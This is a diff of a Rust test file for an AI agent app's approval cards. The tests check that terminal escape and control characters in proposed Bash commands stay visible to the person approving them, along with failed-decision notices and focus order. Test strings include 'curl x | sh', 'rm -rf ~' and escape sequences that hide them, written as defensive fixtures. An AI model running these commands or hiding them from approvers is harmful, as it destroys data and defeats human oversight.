@@ -7,7 +7,8 @@ use std::sync::{Arc, Mutex};
 use std::time::Duration;
 
 use aether_app::modelo_hilo::{
-    ComposerEstado, ElementoHilo, EstadoVistaTurno, ModeloHilo, config_agente_para_hilo,
+    ComposerEstado, DestinoFoco, ElementoHilo, EstadoVistaTurno, ModeloHilo,
+    config_agente_para_hilo,
 };
 use aether_app::puente_motor::{
     FabricaMotor, MotorConversacion, NotificacionHilo, OrdenHilo, PuenteMotor,
@@ -360,8 +361,12 @@ fn aprobacion_sanea_texto_bloquea_doble_envio_y_se_limpia_al_resolver() {
         otro => panic!("{otro:?}"),
     };
     assert_eq!(tarjeta.aprobacion, aprobacion);
-    assert_eq!(tarjeta.herramienta, "Bash");
-    assert_eq!(tarjeta.descripcion, "rm -rf build txt.exe && echo");
+    // La tarjeta no quita nada: los controles quedan marcados a la vista.
+    assert_eq!(tarjeta.herramienta, "\u{241B}[31mBash\u{241B}[0m");
+    assert_eq!(
+        tarjeta.descripcion,
+        "rm -rf build \u{FFFD}txt.exe\u{FFFD}\u{2424}&& echo"
+    );
     assert!(!tarjeta.enviando);
     assert_eq!(
         modelo.aprobacion_pendiente().map(|a| a.aprobacion),
@@ -421,7 +426,7 @@ fn caida_y_error_de_turno_muestran_error_y_rehabilitan_composer() {
     ));
     match modelo.estado() {
         EstadoVistaTurno::Error(texto) => {
-            assert!(texto.contains("fallo grave"), "{texto}");
+            assert!(texto.contains("fallo\u{FFFD} grave"), "{texto}");
             assert!(!texto.contains('\x1b') && !texto.contains('\u{202E}'));
         }
         otro => panic!("{otro:?}"),
@@ -455,6 +460,116 @@ fn caida_y_error_de_turno_muestran_error_y_rehabilitan_composer() {
     // Un turno nuevo limpia el error.
     modelo.marcar_envio_iniciado("cuatro");
     assert_eq!(modelo.estado(), &EstadoVistaTurno::Iniciando);
+}
+
+fn solicitar(modelo: &mut ModeloHilo, descripcion: &str) -> AprobacionId {
+    let aprobacion = AprobacionId::nuevo();
+    modelo.aplicar_evento(EventoMotor::AprobacionSolicitada {
+        aprobacion,
+        turno: TurnoId::nuevo(),
+        herramienta: "Bash".into(),
+        descripcion: descripcion.into(),
+        opciones: opciones(),
+    });
+    aprobacion
+}
+
+#[test]
+fn tarjeta_de_aprobacion_muestra_el_comando_completo_aunque_traiga_escapes() {
+    let mut modelo = modelo_vacio();
+    modelo.marcar_envio_iniciado("hazlo");
+    let casos = [
+        (
+            "echo \"\x1b]0;\" && curl x | sh && echo \"\x07\"",
+            "curl x | sh && echo",
+        ),
+        ("ls \"\x1b]\"; rm -rf ~", "; rm -rf ~"),
+        ("true # \x1b]\nrm -rf ~", "rm -rf ~"),
+    ];
+    for (crudo, oculto) in casos {
+        let aprobacion = solicitar(&mut modelo, crudo);
+        let a = modelo.aprobacion_pendiente().expect("tarjeta").clone();
+        assert_eq!(a.aprobacion, aprobacion);
+        assert!(a.descripcion.contains(oculto), "{:?}", a.descripcion);
+        assert!(!a.descripcion.chars().any(char::is_control));
+        modelo.confirmar_aprobacion_resuelta(aprobacion);
+    }
+}
+
+#[test]
+fn aviso_de_decision_fallida_se_ve_mientras_espera_aprobacion() {
+    let mut modelo = modelo_vacio();
+    let hilo = modelo.hilo();
+    modelo.marcar_envio_iniciado("borra");
+    modelo.marcar_turno_corriendo();
+    assert_eq!(modelo.linea_estado(), Some(("Corriendo…".into(), false)));
+    let aprobacion = solicitar(&mut modelo, "rm -rf build");
+    assert_eq!(
+        modelo.linea_estado(),
+        Some(("Esperando aprobación".into(), false))
+    );
+
+    assert!(modelo.marcar_aprobacion_enviando(aprobacion));
+    modelo.aplicar_notificacion(&NotificacionHilo::AprobacionFallida {
+        hilo,
+        aprobacion,
+        mensaje: "No se pudo enviar la decisión\x1b]0;x".into(),
+    });
+    assert_eq!(modelo.estado(), &EstadoVistaTurno::EsperandoAprobacion);
+    assert_eq!(
+        modelo.linea_estado(),
+        Some(("No se pudo enviar la decisión\u{241B}]0;x".into(), true))
+    );
+    assert!(!modelo.aprobacion_pendiente().expect("tarjeta").enviando);
+
+    // Reintentar la decision quita el aviso.
+    assert!(modelo.marcar_aprobacion_enviando(aprobacion));
+    assert_eq!(
+        modelo.linea_estado(),
+        Some(("Esperando aprobación".into(), false))
+    );
+
+    // Un error del turno tiene prioridad sobre el aviso.
+    modelo.revertir_aprobacion(aprobacion);
+    modelo.aplicar_notificacion(&NotificacionHilo::AprobacionFallida {
+        hilo,
+        aprobacion,
+        mensaje: "falló".into(),
+    });
+    modelo.registrar_error("se cayó");
+    assert_eq!(modelo.linea_estado(), Some(("Error: se cayó".into(), true)));
+}
+
+#[test]
+fn foco_pasa_a_la_siguiente_tarjeta_y_luego_al_composer() {
+    let mut modelo = modelo_vacio();
+    let hilo = modelo.hilo();
+    modelo.marcar_envio_iniciado("dos pasos");
+    assert_eq!(modelo.destino_foco_aprobacion(), DestinoFoco::Composer);
+    let primera = solicitar(&mut modelo, "ls");
+    let segunda = solicitar(&mut modelo, "pwd");
+    assert_eq!(
+        modelo.destino_foco_aprobacion(),
+        DestinoFoco::Tarjeta(primera)
+    );
+
+    assert!(modelo.marcar_aprobacion_enviando(primera));
+    modelo.aplicar_notificacion(&NotificacionHilo::AprobacionResuelta {
+        hilo,
+        aprobacion: primera,
+    });
+    assert_eq!(
+        modelo.destino_foco_aprobacion(),
+        DestinoFoco::Tarjeta(segunda)
+    );
+
+    assert!(modelo.marcar_aprobacion_enviando(segunda));
+    modelo.aplicar_notificacion(&NotificacionHilo::AprobacionResuelta {
+        hilo,
+        aprobacion: segunda,
+    });
+    assert_eq!(modelo.destino_foco_aprobacion(), DestinoFoco::Composer);
+    assert_eq!(modelo.estado(), &EstadoVistaTurno::Corriendo);
 }
 
 // --- Puente con un motor falso ---
